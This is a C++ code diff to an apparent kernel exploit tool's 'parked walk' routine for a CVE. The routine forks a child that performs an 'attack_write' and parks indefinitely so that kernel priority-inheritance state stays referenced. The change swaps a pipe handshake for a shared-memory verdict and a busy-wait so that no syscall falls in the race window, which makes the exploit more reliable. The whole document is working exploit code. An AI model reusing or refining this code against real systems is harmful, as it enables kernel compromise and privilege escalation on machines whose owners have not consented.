     bool Cve2026_43499Policy::parked_write(ExploitSession &session,
                                            const memory::WriteRequest &request,
                                            const char *desc) {
+        /* Lab lever (critical-window discipline): a shared page carries the
+         * verdict, so neither process issues a syscall between the route's
+         * release and the parent's next syscall (the verification open). The
+         * pipe handshake's child write + parent poll/read is exactly the shape
+         * the tcp route lost its write to (2026-11-28). Never set by the
+         * product. */
+        const bool shm_verdict = [] {
+            const char *v = getenv("GHOSTLOCK_LAB_SHM_VERDICT");
+            return v != nullptr && v[0] == '1';
+        }();
+        uint8_t *shm = nullptr;
         int verdict[2] = {-1, -1};
-        if (pipe(verdict) != 0) {
+        if (shm_verdict) {
+            void *p = mmap(nullptr, 4096, PROT_READ | PROT_WRITE,
+                           MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+            if (p != MAP_FAILED) {
+                shm = static_cast<uint8_t *>(p);
+                shm[0] = 0;
+            } else {
+                pr_warning("parked walk: verdict mmap failed errno=%d; pipe\n",
+                           errno);
+            }
+        }
+        if (shm == nullptr && pipe(verdict) != 0) {
             pr_warning("parked walk: pipe failed errno=%d\n", errno);
             return false;
         }
         const pid_t child = fork();
         if (child < 0) {
             pr_warning("parked walk: fork failed errno=%d\n", errno);
-            (void) close(verdict[0]);
-            (void) close(verdict[1]);
+            if (shm != nullptr) {
+                (void) munmap(shm, 4096);
+            } else {
+                (void) close(verdict[0]);
+                (void) close(verdict[1]);
+            }
             return false;
         }
         if (child == 0) {
-            (void) close(verdict[0]);
+            if (shm == nullptr) (void) close(verdict[0]);
             /* Leave the app's session/process group: the parked child must
              * outlive this run, because the kernel's PI state still references
              * the waiter stamped into its kernel stack. */
             (void) setsid();
+            /* Lab lever: a distinct comm lets the guest's kprobe filters
+             * isolate this child (and its route threads) from the spray's
+             * 272 ghostlock children. Diagnostic; never set by the product. */
+            if (const char *v = getenv("GHOSTLOCK_LAB_PARK_COMM");
+                v != nullptr && v[0] == '1') {
+                (void) prctl(PR_SET_NAME, "glk-insert");
+            }
             support::arm_parked_walk();
             pr_info("parked walk: pid=%d fires \"%s\"\n",
                     static_cast<int>(getpid()), desc);
             const bool ok =
                     Cve2026_43499Policy::attack_write<M>(session, request, desc);
-            const uint8_t value = ok ? 1U : 0U;
-            const ssize_t sent = write(verdict[1], &value, sizeof(value));
-            (void) sent;
-            (void) close(verdict[1]);
+            if (shm != nullptr) {
+                /* Userspace store; the pause below is the only syscall after
+                 * the route. */
+                __atomic_store_n(&shm[0], ok ? 1U : 2U, __ATOMIC_RELEASE);
+            } else {
+                const uint8_t value = ok ? 1U : 0U;
+                const ssize_t sent = write(verdict[1], &value, sizeof(value));
+                (void) sent;
+                (void) close(verdict[1]);
+            }
             for (;;) pause();
         }
-        (void) close(verdict[1]);
-        struct pollfd pfd{};
-        pfd.fd = verdict[0];
-        pfd.events = POLLIN;
         bool ok = false;
-        const int ready = poll(&pfd, 1, kParkedWalkVerdictMs);
-        if (ready > 0) {
-            uint8_t value = 0;
-            const ssize_t got = read(verdict[0], &value, sizeof(value));
-            ok = got == static_cast<ssize_t>(sizeof(value)) && value != 0;
-            if (!ok) {
+        if (shm != nullptr) {
+            /* The page is intentionally not unmapped: munmap before the
+             * caller's verification open would be another syscall in the
+             * window (lab run; 4 KiB). */
+            uint32_t spins = 0;
+            /* Lab-only budget: the route's pselect window is ~200 ms and the
+             * earlier 2e8 iterations expired just before the child's verdict
+             * (every device attempt logged "no verdict (spin)"). The loop is
+             * pure userspace in the parent; no syscall enters the window. */
+            constexpr uint32_t kShmVerdictSpins = 4294967295U;
+            while (__atomic_load_n(&shm[0], __ATOMIC_ACQUIRE) == 0 &&
+                   spins < kShmVerdictSpins) {
+                ++spins;
+                __asm__ volatile("" ::: "memory");
+            }
+            const uint8_t value = __atomic_load_n(&shm[0], __ATOMIC_ACQUIRE);
+            ok = value == 1U;
+            if (value == 0U) {
+                pr_warning("parked walk: no verdict (spin); child pid=%d left "
+                           "parked for \"%s\"\n", static_cast<int>(child), desc);
+            } else if (!ok) {
                 pr_warning("parked walk: child reported a miss for \"%s\"\n", desc);
             }
         } else {
-            pr_warning("parked walk: no verdict in %d ms; child pid=%d left "
-                       "parked for \"%s\"\n",
-                       kParkedWalkVerdictMs, static_cast<int>(child), desc);
+            (void) close(verdict[1]);
+            struct pollfd pfd{};
+            pfd.fd = verdict[0];
+            pfd.events = POLLIN;
+            const int ready = poll(&pfd, 1, kParkedWalkVerdictMs);
+            if (ready > 0) {
+                uint8_t value = 0;
+                const ssize_t got = read(verdict[0], &value, sizeof(value));
+                ok = got == static_cast<ssize_t>(sizeof(value)) && value != 0;
+                if (!ok) {
+                    pr_warning("parked walk: child reported a miss for \"%s\"\n",
+                               desc);
+                }
+            } else {
+                pr_warning("parked walk: no verdict in %d ms; child pid=%d left "
+                           "parked for \"%s\"\n",
+                           kParkedWalkVerdictMs, static_cast<int>(child), desc);
+            }
+            (void) close(verdict[0]);
         }
-        (void) close(verdict[0]);
         return ok;
     }
 
